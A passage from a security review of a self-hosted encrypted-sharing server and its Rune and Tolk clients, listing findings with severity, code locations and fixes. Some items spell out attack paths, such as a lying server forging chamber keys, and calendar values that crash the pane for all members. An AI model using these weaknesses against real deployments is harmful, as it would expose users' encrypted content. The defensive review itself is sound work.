+- What: (a) `seal()` catches only CryptoException: a Trustee row with `previous_circle_key` set and `previous_key_id` NULL (neither is sealed) throws a NullPointerException which stops the whole rewrap batch at the same row each run, against "one bad row doesn't keep the job from the rest" (a facet of R2-DATA-8). (b) `retire()` answers true from its first check even when the swap removed nothing. (c) `startUnauthenticatedRead` takes `last == 0` as "never", but `System.nanoTime()` may be 0 or negative. (d) The writing side of a stream never checks the count of chunks against 2^32 (256 TiB at 64 KiB; the unknown-length path has no bound). (e) A range read which ends before the last chunk does not see a cut at a chunk border (it is in the nature of the format, and not in SECURITY.md). (f) `offer()` runs the claim of the database on the thread of the request (up to 20 s), where its Javadoc says the request is not held up.
+- Reproduction: Not run.
+- To close it: Each is a line or a sentence.
+
+#### R9-FEAT-5: Small items of the Circle, data and feature code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: ProcessTrusteeManager.java :302-323; ProcessCircleManager.updateCircle :243-291; ProcessDataManager.java :268-289; FetchDataManager (root listing); FeatureManager.java :230-233, :264-267
+- What: (a) `chamberVersion` reads `JsonNumber.intValue()`: 4294967298 and 2.9 are read as 2, a value a client reads otherwise can pass the compare-and-set. (b) `updateCircle` with a `circleKey` goes round the version check of `setSecrets`, so the key version can go down (E2E.md promises it only rises). (c) The comment "Even the last administrator may leave" is stale: the code and SECURITY.md refuse it. (d) DELETE does not refuse the id of a thumbnail as UPDATE, COPY, MOVE and upload do. (e) A root listing with `includeHidden` shows the folder of a feature which is OFF. (f) `enterWrite()` runs before `onlyStoneAdministrator()`, so one who is refused took a write place first.
+- Reproduction: Not run.
+- To close it: Each is a line.
+
+#### R9-HTTP-3: Small items of the HTTP layer
+
+- Severity: Info; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus/pom.xml (quarkus-rest-jackson, no `StreamReadConstraints`); the `@NotNull` request parameters of the services; ByteRange.parse; UploadDataManager.rolledBack / rootMessage; RateFloor.nanosLeft
+- What: (a) A String field of a request is probably capped at Jackson's 20,000,000 characters: with `eds.data.max.inline.size` above about 15 MiB an entry content is received whole and answered with a bare 400 (not confirmed: the default of Quarkus was not read). (b) A body of `null` or no body on an RPC endpoint is probably answered by the framework's own constraint answer, which names the Java method (a facet of HTTP4-7). (c) `ByteRange` takes a sign (`bytes=+5-+9` is served; `bytes=--5` and `bytes=-0` are 416 where the comment says "ignored"). (d) A failed upload whose cause is neither SQL, EDS nor JCE answers with the text of the cause, against "Errors tell nothing of their cause". (e) The pace floor of a download has no cap on the credit earned: after 1 GB in ten seconds a client may be silent for hours but for the 60 s of a write, so it holds its place until the transaction timeout (SECURITY.md accepts the floor as a cost, not a protection).
+- Reproduction: (c) and (d) read in the code; (a) and (b) not confirmed.
+- To close it: (a) set the constraint to match `BodyCounter.limit`; (b) a mapper for ConstraintViolationException; (c) digits only; (d) a fixed text and a reference; (e) cap the credit.
+
+#### R9-DATA-3: Reads and bulk statements over sealed columns which do not check a seal, and small items of the persistence code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MemberEntity.java :70 (`member.removeExpiredInvitations`); TrusteeEntity.java :98-117; FeatureDao.findEntriesOlderThan; ManagementBean.java :292-295; SchemaManager.java :316; StartupBean.initializeSettings; DataTypeEntity `type.findByName`; CommonDao.java :1363 (REVIEW.md R4-8); FeatureManager.refuseClosedBelow (R4-10); eds-schema.sql :220 (R4-11)
+- What: (a) The sweep deletes by the sealed `invitation_expire` without loading the row: a database writer who sets the column on an account has the stone delete it (the same as a delete by hand). (b) The "last Trustee" and "last Administrator" queries use `not exists` over Trustee rows which are not verified. (c) Entries are pruned by the unsealed `added`; `next_position` is unsealed. (d) `SettingsSharing.changed()` runs for every settings request, reads too, so each read makes every peer load the settings. (e) A database migrated past this build while it waited for the schema lock is reported as "upgrade failed", not "database is newer". (f) An unverified `eds.is.ready` row is copied into memory before the MasterKey is loaded. (g) `type.findByName` uses the `lower()` of the database, the unique constraint is case-sensitive. From REVIEW.md 9.3, never rows: (h) `findMemberOfHighestPasswordCost` runs under `withoutCheck`, a later eager association in that window would load unchecked (R4-8); (i) `refuseClosedBelow` walks the subtree a second time while the Circle row is locked (R4-10); (j) `eds_members.invited_by` has no index (R4-11).
+- Reproduction: Not run.
+- To close it: No authority is gained by any of them; each is a note or a line.
+
+#### R9-HTTP-7: Small items of the socket and the transport layer
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: TlsCertificateCheck.java :53-64; BodyReceiver.java :386-392; SocketHub.java :250, :314-330, :1290-1296; SanitizerSchedule
+- What: (a) The certificate check reads the kind of the public key of the first PEM certificate only: not `notAfter` or `notBefore`, and not the p12 and jks stores which `SecureTransport.KEY_STORES` takes. A stone with an expired certificate starts without a word, and HSTS (a year) then keeps the browsers out (see R6-HTTP-14). (b) `Pending.release()` (`give = taken; taken = 0`) can run from the exception handler of the request and from the end handler at once and give the same bytes back twice; the pool is then counted too low until `BodyGate.give` throws in an end handler (plausible: a reset exactly as a worker ends the answer). (c) `scheduleAtFixedRate(this::closeExpired, ...)` stops for good if one run throws (no path which throws was found). (d) A connection evicted from the pre-AUTH places between its `admit` and its `clients.put` is not closed until the 5 s timer. (e) The account name of an identity is taken at AUTH: presence and signals carry the old name after a rename. (f) The sanitizer schedule has no `concurrentExecution = SKIP` (on H2 a run over an hour would overlap; R6-DATA-12).
+- Reproduction: Not run.
+- To close it: (a) `checkValidity()`, a warning within 30 days of the end, the same in a health check; (b) an AtomicLong and `getAndSet(0)`; (c) a try around the body; the others a line each.
+
+#### R9-E2E-1: Tolk does not encrypt the names of files and folders in a chamber, and neither client sends a Name Key
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Fix first: Tolk refuses chambers
+- Where: eds-cli/internal/commands/transfer.go :120 (`AddData{DataName: dest.name}`), files.go :142, :199, :387-402; service/files.go :19-44, :139; tui/io.go, filespane.go :164; eds-cli/internal/e2e (no function for a name); eds-quarkus/src/main/webui/src/e2e/names.ts (`protectName`, `revealName`); no `nameKey` in webui/src or eds-cli
+- What: E2E.md ("Names"), SECURITY.md :58 and TOLK.md :342 say a client encrypts the name in a chamber and sends a Name Key, so the stone sees ciphertext. Rune encrypts; Tolk has no code for it: `tolk send "tax return 2026.pdf" work:Vault` stores the name readable by the stone and in a dump of the database. The other way round, a file Rune wrote shows in `tolk ls` under its Base64url ciphertext and can not be addressed by its name. No client sends a Name Key, so the stone's check of a name which exists already does nothing in a chamber (two files of one name in one folder). Found by four reviewers; the Tolk reviewer showed it on the fake stone (the entry is found under the plain name, the content starts with `EDSE`). NAMES-CHAMBER-1 knew only that Tolk checks fewer name rules.
+- Reproduction: `tolk room new --chamber`, `tolk send <file>`, read `eds_metadata.name`.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). So the fix on Tolk's side is not to port the name encryption but to keep Tolk out: it shows a chamber as one and refuses to read or write in it. The Name Key is then Rune's alone to build, or to take out of E2E.md.
+- To close it: Tolk: refuse every file act in a chamber (send, get, ls of names, mkdir, rename, mv, cp, the TUI too) with a line which says to use Rune, and take the chamber code out of Tolk or park it, until end-to-end encryption in Tolk has a design. Rune: send the Name Key with a vector in `vectors.json`, or take the Name Key out of E2E.md and SECURITY.md. The documents: E2E.md, SECURITY.md :58 and TOLK.md :342 no longer say that Tolk encrypts names.
+
+#### R9-E2E-2: The removal of a member often leaves the key of a chamber unchanged, without a word: always in Tolk's TUI, in several cases in Tolk's CLI and in Rune
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Fix first (Rune); Tolk refuses chambers
+- Where: eds-cli/internal/tui/rooms.go :395-404 (`removeMember` calls `RemoveTrustee` only); commands/rooms.go :663-673 (the one caller of `ChangeKey`, only for `KindReady`); eds-quarkus/src/main/webui/src/account.ts :288-299 (`removeMember`), e2e/rooms.ts :358-378 (`changeKey`)
+- What: TOLK.md and E2E.md say a removal changes the key. It does not when: the removal is done in `tolk chat` (never); the device which removes is locked, waiting or behind, or is the Stone Administrator who is not a member (both clients: no key change and no note); the member leaves by themselves, or the account is deleted (Rune); the key change fails after the removal went through (both: the member is gone from the list and no command or button does the change later). The one who left keeps the key in force and, with the stone or a copy of its database, reads what is written afterwards, which is the adversary a chamber is for. Nothing records that a change is owed, and no other administrator's client takes it up.
+- Reproduction: Remove a member of a chamber in `tolk chat`; the version of `circleKey` is as before.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). Tolk's part of this row closes when Tolk no longer removes members of a chamber (or no longer administers rooms at all). Rune's part stays as written.
+- To close it: One function "remove and change the key" in each client, used by every front end, which changes the key first (the remaining members, an empty secret for the one removed) and then removes; refuse or warn when this device can not change the key; an explicit "change the key" (`tolk key rotate --room`, a button for administrators); a client of an administrator which is ready changes the key when it sees that the set of Trustees shrank.
+
+#### R9-E2E-3: A stone which lies turns a chamber into a plain room on a device which has not seen it yet, and the member writes in clear
+
+- Severity: High; read in the code again by the coordinator
+- Scope: Chambers; relevance: Owner decision
+- Where: eds-quarkus/src/main/webui/src/e2e/rooms.ts :86-92 (`open`: no `circleKey` -> `stripped` only if `knownChambers` has it, else PLAIN), :175-178 (`protect` returns the plain bytes for a room); eds-cli/internal/service/chamber.go :309-334 (the same; a 403 or 404 for the Circle is taken as "it is a room"); service/device.go :78-108
+- What: Both clients learn that a room is a chamber from the `circleKey` the stone answers. The guard ("stripped") works only where the device remembers the chamber: not in a new browser profile, a private window, after the site data was cleared, with a new Tolk configuration, or in Tolk as long as the device has no account key (nothing is kept then, where Rune keeps the list in any case). A stone which leaves the mark out gets the content in clear. Tolk's device memory is also lost in silence (a file which is missing, cut or fails its check "starts anew") and is written whole through one fixed temporary name without a lock, so a long-running TUI overwrites what `tolk key accept` stored. Neither SECURITY.md ("What a chamber protects against", :67-84, which ends "The claims stop at what the table says") nor E2E.md names this.
+- Reproduction: Not run. A stone answering `getCircleById` without `circleKey` to a browser profile which never opened the chamber.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). Tolk's part closes with R9-E2E-1; but a Tolk which treats what the stone calls a plain room as one still uploads in clear into a chamber the stone hides, so "Tolk refuses chambers" needs the same answer to "how does a device know".  Rune's part stays.
+- To close it: A design decision: carry the fact "this room is a chamber" where the stone can not take it away (in the invitation link and the device link, in the vault of the account, or signed by the administrator), and show a room which was never seen on this device as "not yet confirmed" before the first write. Tolk: keep the list of chambers without keys, warn when the device file fails to open, a lock and a temporary file of its own. At the least the sentence in SECURITY.md and E2E.md.
+
+#### R9-E2E-4: What a lying stone can do to a chamber beyond what SECURITY.md lists
+
+- Severity: Medium; traced by the reviewer
+- Scope: Chambers; relevance: Owner decision
+- Where: eds-cli/internal/service/chamber.go :342-357, e2e/e2e.go :396-431, :516-529; eds-quarkus/src/main/webui/src/e2e/device.ts :83-92, e2e/rooms.ts :320-351, components/room-members.ts :65; eds-cli/internal/commands/chamber.go :254-300 (`key accept`); service/chamber.go :680 (`NewEncrypter(..., circleID, "", nil)`); e2e/convention.ts :2, e2e/e2e.go :2 ("suite 1: P-384")
+- What: (a) A room key of the stone's own making: a Trustee secret is an anonymous wrap to the member's public key, and everything in its label is known to the stone; with a `circleKey` whose `earlier` is empty the stone gives a member a key it made, the client is "ready", and what that member writes from then on the stone reads (old content looks like an ordinary key change). No colluding member is needed; both clients. (b) The memory of member keys is per browser profile (and per Tolk device file): on a fresh one every key is "new", is remembered and gets the room key at sight; the repair runs before the fingerprints are drawn and nothing says that a key was just trusted. (c) `tolk key accept <user>` takes whatever key the stone serves at that moment, wraps the room key to it and prints the fingerprint afterwards. (d) The content of a file is sealed with an empty context, so a stone can serve file A of a chamber as file B of the same chamber. (e) The keys of a chamber are wrapped with P-384 alone, while a room's keys in the stone use ML-KEM-1024 with P-384: the stricter mode has the weaker protection against a future quantum computer, and SECURITY.md (:38, :44, :73) and the README do not say that chambers differ.
+- Reproduction: Not run.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). Item (c) falls away with Tolk's chamber commands. A consequence to decide: SECURITY.md :74 says a chamber is protected against a changed stone only "read by a client which does not take its code from it (Tolk); not protected in Rune, whose code comes from the stone". Without Tolk in chambers no client of 2.0 gives that protection: the table then reads "not protected" in that cell, until Rune can be had from somewhere other than the stone it talks to.
+- To close it: (a) remember the fingerprint of the room key and the highest version per chamber and refuse a silent change; in the long run a secret signed by the administrator. (b) show a key seen for the first time as "new, not compared" and ask before the first wrap on a device with an empty memory. (c) `key accept` takes the fingerprint which was compared and accepts on a match only. (d) the id of the object in the context. (e) a sentence in SECURITY.md, and a hybrid suite 2 when the browsers have ML-KEM. All of it at least in SECURITY.md.
+
+#### R9-E2E-5: States of a chamber from which neither client finds its way back
+
+- Severity: Medium; traced by the reviewer
+- Scope: Chambers; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/e2e/rooms.ts :103-109, :342-348, :368-374, :381-383; e2e/convention.ts :156-166, :373-377; account.ts :132-147; invitation.ts :42-68; e2e/identity.ts :101-128; components/keys-dialog.ts :99-121; eds-cli/internal/service/chamber.go :573; commands/account.go :292-314, commands/chamber.go :80-85, :153-160
+- What: (a) A member whose public key is not a point of the curve (set through the API by any member, READ too; the stone stores what it is given) makes Rune's `repair()` and `changeKey()` throw for the whole chamber, every 5 to 30 s for as long as it is open, and `addMember` for that account; Tolk checks the point and treats it as no key. (b) An invitation which was accepted but whose secret was lost before it was adopted (a reload or a closed tab while the recovery key is copied; the secret is in the memory of the page only) leaves the member without the key for good: `repair()` leaves a secret of the kind "invite" alone and the administrator sees "invited, not joined yet". (c) A secret wrapped to a key the member has replaced is "current" to the administrator and unreadable to the member; the "The key changed, Check, accept" flow repairs nothing (both clients; plausible, a path of Tolk which clears it was not ruled out). (d) One entry of `earlier` in `circleKey` which can not be read makes every `protect` and `reveal` of the chamber fail on the device (both clients). (e) The recovery key of new chamber keys is shown once, after the stone has stored the vault: if the tab dies (Rune), or a later step of `tolk accept`, `key create` or `room new --chamber` fails in JSON mode (Tolk: the note is silent there and the text "Tolk keeps it in the container" is untrue), it was never seen, and no flow of Rune or Tolk makes new keys for an account which has a vault ("the person sets up new keys" of E2E.md can not be reached; `forgetAccountKey` is never called). (f) `createRoom` in Rune and `room new --chamber` in Tolk leave a plain room of the wanted name when the second step fails.
+- Reproduction: Not run (read in the code by the reviewers of Rune and of Tolk).
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). The Tolk halves of (c), (d), (e) and (f) fall away with its chamber commands; Rune's stay.
+- To close it: (a) check the point in `parsePublicKey` and skip that member; (b) adopt before the dialog which blocks, adopt when the link is opened for an account already logged in, let an administrator repair after a fingerprint check; (c) a client which can not open its own secret empties it; (d) skip the bad version and tell; (e) a "new keys" flow with the passphrase in both clients, the recovery key shown before the commit or always on stderr; (f) delete the room or say so.
+
+#### R9-E2E-6: "Room or chamber is chosen when the Circle is created and stays" is a rule of the clients only: the stone does not know the difference and does not keep it
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Chambers; relevance: Owner decision (a schema change: before go-live)
+- Where: accessories/design/E2E.md :30-34 ("The variant is chosen when the Circle is created and stays ... In the backend there are no such words: the stone does not know the difference"), :181 ("Its presence is what makes a room a chamber"), :239-244 ("The stone cannot keep them out"); eds-schema.sql (`eds_circles`: no column for it); CircleEntity.sealFields :165-173 (`circle_key` is not in the seal); ProcessTrusteeManager.setSecrets :243-262; ProcessCircleManager.updateExternalCircleKey :268-292; eds-quarkus/src/main/webui/src/e2e/rooms.ts :246-256 (`makeChamber`), account.ts :19-26
+- What: What makes a Circle a chamber is the content of its `circleKey`, a text of the clients which the stone stores without reading. So nothing in the stone holds the rule of E2E.md: (a) a Circle Administrator can make a room a chamber at any later time (`setSecrets` with a shared value), which leaves its old content in clear inside a "chamber"; (b) `updateCircle` with another `circleKey` makes a chamber a plain room again for every device which has not seen it, and goes round the version check (R9-FEAT-5 b); (c) `circle_key` is outside the row seal; (d) the clients make a chamber in two steps (the Circle, then the key), so a failure between them leaves a room of that name (R9-E2E-5 f); (e) the stone can not refuse a client which does not know chambers and writes in clear into one (E2E.md says so; it is what Tolk does with names, R9-E2E-1), and can not tell Tolk that a Circle is none of its business (R9-TOLK-9). A sealed flag on the Circle, set at creation and never changed, closes all five. **It does not close R9-E2E-3:** the flag is the stone's own answer, so a stone which lies leaves it out as it leaves the `circleKey` out; against that only something the client holds from elsewhere helps (the invitation link of a chamber carries its invite secret already, so the invited device knows; the creator knows; what is missing is a second device of the same account, for which the vault or the device link could carry the list of chambers).
+- Reproduction: Read in the code and E2E.md.
+- Owner (2026-12-10): A Circle is a room or a chamber from its creation, and it neither can nor should change; a flag in the table itself may help with that.
+- To close it: A column of `eds_circles` (`chamber`, not null, default false) in the row seal; `createCircle` takes it with the `circleKey` and the first secret in one request and nothing changes it afterwards; `setSecrets` and `updateCircle` refuse a shared value for a room and anything but a shared value of the next version for a chamber; the Circle answer carries it. With it the stone can hold the outer form for a chamber: content and entries must start with the convention's header (`EDSE`), a name must come with a Name Key (or the Name Key leaves the design, R9-E2E-1), and a client which does not say that it knows chambers is refused there. The stone still can not check that what it is given is encrypted well, and E2E.md says that. In the clients: the device memory and R9-E2E-3 stay as they are.
+
+#### R9-RUNE-1: An open Rune keeps the key of a chamber it has read once: after a key change by another device it goes on writing under the old key
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Rune; relevance: Fix first (proposal)
+- Where: eds-quarkus/src/main/webui/src/e2e/rooms.ts :61-79 (`roomState` kept for the life of the page), :45, :141, :377 (`ROOM_CHANGED` is sent, nothing in `src` listens)
+- What: `forgetRooms` runs at logout, on a change of the own keys and on a 412 only. After an administrator removed X and changed the key, every other member with Rune open stays "ready" on the old version: new chat entries, files and names are written under the key X still holds until the tab is loaded anew, and every entry under the new key shows "written under key 2 of the room, which this device does not have". One who is no administrator never heals (`tendChamber` answers `again: false` for ready). No attacker is needed.
+- Reproduction: Two browsers in one chamber, change the key in one, write in the other.
+- To close it: Forget the room and open it again when a content names a version above the highest held, on the `joined` of the socket and on a reconnect; listen to `ROOM_CHANGED`; refuse to write when the version of the stone's `circleKey` is not the one held.
+
+#### R9-RUNE-2: The chat: a pane which is hidden counts as read to its end, and what is typed while a file uploads is sent as that file's caption
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/components/chat-pane.ts :811-814 (`isAtEnd`), :621-634, :498-516 (`share` reads `this.text.value` after the upload), :232-250 (`show` clears neither the text nor the reply), :256-264, :55, :58, :719-733; notifications.ts :123
+- What: (a) A pane with `display: none` has heights of 0, so `isAtEnd()` is true: on a phone (every pane but the one in view is hidden) and for a hidden pane on a desktop each new message of the open room is "seen": no unread mark, no notification, and a second later a read receipt for a message nobody saw. (b) `share()` sends the content of the one text box, which all rooms share, when the upload has ended: text typed meanwhile, also in another room or chamber, is posted as the caption in the room of the upload; a reply chosen in room A stays armed in room B. (c) The answer of `listMembers` is applied without a check of the room shown: names, the delete buttons of an administrator and the "read by everyone" ticks of the room before. (d) The maps of messages and files are never emptied between rooms: a message of a plain room whose `reply` is the id of a chamber message seen before shows that message's author and 80 characters of it as the quote.
+- Reproduction: (a) and (b) read in the code by the coordinator; not clicked.
+- To close it: (a) `isAtEnd()` is false when the scroller has no layout; (b) take the caption before the upload starts, a draft and a reply per room; (c) `if (this.shown !== shown) return`; (d) empty both maps in `show()`.
+
+#### R9-RUNE-3: The calendar: one entry written by hand takes the calendar of the room from everybody, and a call planned for the room is announced to nobody
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/features/calendar.ts :231-237, :385 (DURATION), :94-100, :553-574, :601-623 (repeat), :116-122; components/calendar-pane.ts :211-214, :527, :1155, :1307, :1323; reminders.ts :48, :52-60 (`allEntries(circleId, 'calendar', 'event', ...)`)
+- What: (a) `parseEvent` and `occurrences` throw on values a member can write (`DURATION:PT999999999999H`, `RRULE:FREQ=YEARLY;INTERVAL=8000`) and no caller keeps one bad entry apart: with one `event` entry named `repeat/x` the pane shows an error line to everybody, export and import fail, the reminders of the room stop, and no administrator can remove the entry in Rune, as nothing is drawn. FEATURES.md says "a damaged entry shows as damaged, it does not break the others". (b) The reminders read entries of the kind `event` only; an entry for nobody or for others is stored as `activity`, which is the usual case of a room call: the form promises "Everyone in the room whose Rune is open is told ten minutes before and when it starts" and nobody is told; the reminders also read this month and the next only, so a call which began last month is missed, and a notice for a call longer than about 24.8 days passes a delay above 2^31 ms to `setTimeout` and closes at once. (c) A repeat rule which burns all 6000 tries builds about 12,000 `Intl.DateTimeFormat` on every draw; a few dozen such entries of one writer freeze the calendar (the fault of RUNE4-1, found again).
+- Reproduction: (b) read in the code by the coordinator; (a) and (c) by the reviewer.
+- To close it: (a) a try around `parseEvent` and `occurrences` per entry, counted as damaged; bounds for DURATION, INTERVAL and COUNT; (b) read both kinds, as the pane does; (c) one formatter per zone and a jump ahead for monthly and yearly rules.
+
+#### R9-RUNE-4: Writes of several steps take the room from what the pane shows now, not from where the act began; panes show the data of the room before
+
+- Severity: Medium; traced by the reviewer
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/components/calendar-pane.ts :1275-1290, :1313-1315; components/plans-pane.ts :57-62, :102-106, :222, :238-243, :288-290, :333-335, :367; components/chat-pane.ts :493-499; media.ts :105-110, :128-136
+- What: (a) The import of an `.ics` with 100 events into chamber A (a round trip each) goes on in room B when the person changes the room meanwhile; with a form or "Share in the chat" open, a click on a notification changes the room under it and the entry or the files go to the other room. (b) The plans pane assigns its list before it checks the room, and puts the body of a plan in place after an awaited join without a second check: titles, expenses and balances of room A under room B, with buttons which write to A. (c) The cache of thumbnails is keyed by the thumbnail id alone: a hit goes round the check of the room and of the chamber, so a stone which showed a thumbnail in a plain room shows its own picture as the thumbnail of a chamber file; and a plain room's URL with its token is kept "until logout" and fails when the token has ended.
+- Reproduction: Not run.
+- To close it: Take `circleId` once at the start of an act and carry it through; assign after the check and check again after each await; key the cache by room and thumbnail id.
+
+#### R9-RUNE-5: Location: the choice to report survives leaving the room, and nothing outside the pane shows that this device reports
+
+- Severity: Medium; traced by the reviewer
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/features/reporter.ts :160-181; components/app.ts :195
+- What: `stopReporting` empties the memory only; `localStorage['rune.location.<member>']` keeps the mode of the room and `startReporting` restores it at every login, and a removal by an administrator (the socket's `left`) does not call it at all. A member who chose "track", left or was removed, and is added again (or the feature is switched on again) reports position and track again without being asked; while the access is gone every fix of the position tries a `join`. The one sign of reporting is the select inside the Location pane of that room.
+- Reproduction: Not run.
+- To close it: Delete the stored choice on `room-left`, on `left` and when the feature is gone; a lasting mark "reports the location to N rooms".
+
+#### R9-RUNE-6: Calls: two entries at once leave a microphone or camera running, "Join" switches the camera on by the caller's choice, and signals are taken from members who are not in the call
+
+- Severity: Medium; traced by the reviewer
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/calls.ts :291-302, :368-402, :486-496, :532-537; features/calls.ts :187-199; components/call-panel.ts :39-43, :120-124; components/chat-pane.ts :313-318; reminders.ts :45
+- What: (a) `enter()` checks `this.current` after `getUserMedia` but not after the awaited read of the relay entries: a double click on "Voice call", or Accept during a join, makes two sessions, the stream of the first is never stopped (the capture light stays on until a reload) and its `join` is out. `accept()` does not look whether the call still rings after the permission prompt: an "active" call with nobody, microphone on. (b) The "Join" of the notice "X started a call" and of a due call passes the media of the one who started it: with `video` the camera is asked for (without a prompt if it was allowed before) and the notice does not say it is a video call. (c) `full` is taken from any member of the room while there is no link, so a member who is not in the call keeps everybody from starting or entering one; `RoomCalls.note` removes a peer on `leave` without checking who sent it; each new call id makes a ringing card, a tone and a missed-call notice which never ends, without a cap; in a chamber the sealed signal does not bind its sender, as the location signal does.
+- Reproduction: Not run (no browser with a microphone and a camera has seen calls at all: RUNE.md).
+- To close it: (a) an "entering" flag set before the first await; in `accept`, look at `ringing` again after `enter`; (b) join with voice, or offer both; (c) `full` only from a peer announced by `here` or `ongoing`, the owner checked in `note`, a cap of ringing per member, the sender in the context.
+
+#### R9-RUNE-7: The end of a Session: `sessionEnded()` is not bound to the Session which ended, the socket's retry does not look at a logout, a logout keeps screen and keys until the stone answers, and the state of the notifications outlives it
+
+- Severity: Low; traced by the reviewer
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/session.ts :116-123, :144-154, :173; socket.ts :79-85; account.ts :156-169; e2e/identity.ts :63-154; notifications.ts :25-26, :108-116
+- What: (a) After a lost connection the retry timer (up to 30 s) calls `connect()` without a look at the Session: after a logout it sends AUTH with no token, the stone closes with 1008 and `sessionEnded()` draws the login form anew (what is being typed is gone) and, if a login ended meanwhile, removes that new Session; any late 401 of the account before does the same, and a change of the passphrase races the 1008 of the old Session against the new login (running downloads are dropped). (b) `eds-logout`, which takes the app down and forgets keys and rooms, is sent after the awaited end of the downloads (up to 15 s) and the logout request, which has no timeout: on a hanging connection decrypted content stays on the screen and the room keys in memory. (c) `loadKeys`, `createKeys` and `unlockKeys` do not look at the Session after their awaits: a late answer for account A after a change to B in the same tab leaves A's key pair in place for B (plausible; it needs a logout and a login inside one request). (d) The unread counts and names are never emptied, so the next account of the tab starts with the count of the one before in the title; the handler of a click on a notification points at the first, detached list of rooms; a message still being decrypted at the logout can raise a notification afterwards.
+- Reproduction: Not run.
+- To close it: (a) pass the token which ended and ignore the call when the current one differs; look at the Session when the timer fires; (b) send the event first, then clean up, with a short timeout on the logout; (c) compare the member after each await; (d) a `stopNotifications()` when the app is taken down.
+
+#### R9-RUNE-8: Rune can not claim a new stone: it has no field for the claim code
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: Rune; relevance: Owner decision
+- Where: eds-quarkus/src/main/webui/src/ (no `claimCode` in any source of Rune); accessories/design/RUNE.md :1246-1259 ("Rune is not changed yet"); ClaimCode.java
+- What: A stone which is no test stone needs the claim code for its first account. The first account of a production stone can therefore be made by Tolk, the `stone` script or `eds.sh masterkey load` only; "just open a browser" (the website) does not hold for the first step.
+- Reproduction: Open Rune on a fresh stone with a database URL.
+- To close it: The optional field under the passphrase which RUNE.md describes, or a sentence where Rune's first run is described.
+
+#### R9-RUNE-9: A drag from another page posts a message or moves a file without a question
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: Rune; relevance: Accept (proposal)
+- Where: eds-quarkus/src/main/webui/src/components/chat-pane.ts :191-200; components/files.ts :266-281
+- What: The drop handlers trust `application/x-rune-data` and `application/x-rune-name` of any source: a drag from a hostile page onto the chat sends a message with the attacker's text and file id, a drop on a folder calls `putDataById` for an id of the attacker's choice. It needs a browser which passes such types between origins and a deliberate drag.
+- Reproduction: Not run.
+- To close it: A random mark of the page set at `dragstart` and asked for at the drop.
+
+#### R9-RUNE-10: Small items of Rune
+
+- Severity: Info; traced by the reviewer
+- Scope: Rune; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/webui/src/main.ts :89, account-settings.ts :68-72; components/plans-pane.ts :238-243; components/chat-pane.ts :112, :732, :841-845; components/circles.ts :291; chat.ts :112; e2e/names.ts :49-57; stones.ts :21-30; e2e/convention.ts :430-438; components/location-pane.ts
+- What: (a) If `myAccount()` fails at the login the app starts with the copy of the browser: one whose account says "not shown online" is shown online on a fresh or shared device (plausible). (b) "Put into the calendar" writes an entry for nobody as the kind `event` and finds the earlier one by the substring `UID:plan-`. (c) Literals which are not translated (`someone`, `an earlier message`, `a deleted message`, `unread messages`, `Rune invitation`); the own messages are marked "You", as is an account of that name. (d) Receipts are read with a limit of 200. (e) Years 0 to 99 are read as 1900 to 1999. (f) The Location pane, its open select too, is built anew at every fix. (g) The object URL of a preview is revoked on `load` only. (h) A plain name in a chamber is shown as a decrypted one is (files and entries are marked or refused). (i) The status keys of other stones stay in `localStorage` in clear over a logout (WEB-3). (j) Room keys are bytes in memory and not wiped by `forgetRooms`; a `version` above 2^32 wraps in the content header (only an administrator sets it; the same in Tolk, e2e.go :629).
+- Reproduction: Not run.
+- To close it: Each is a line or two.
+
+#### R9-TOLK-9: Tolk as it is built does more than its three tasks and less than the third: what is outside them, and what is missing
+
+- Severity: Medium; read briefly by the coordinator, not reviewed
+- Scope: Tolk; relevance: Decided (owner, 2026-12-10): three tasks; files only
+- Where: eds-cli/internal/commands (chamber.go, chat.go, features.go, featureuse.go, plan.go, recovery.go, rooms.go; files.go, transfer.go; status.go; settings.go, account.go); eds-cli/internal (e2e, chat, features, qr, tui, service/chamber.go, service/device.go); client/api.go :571-579 (`Settings`, `ChangeSettings`); accessories/design/TOLK.md (Goals; "Rooms and chambers" :754; "Features" :842; "Presence and calls" :915)
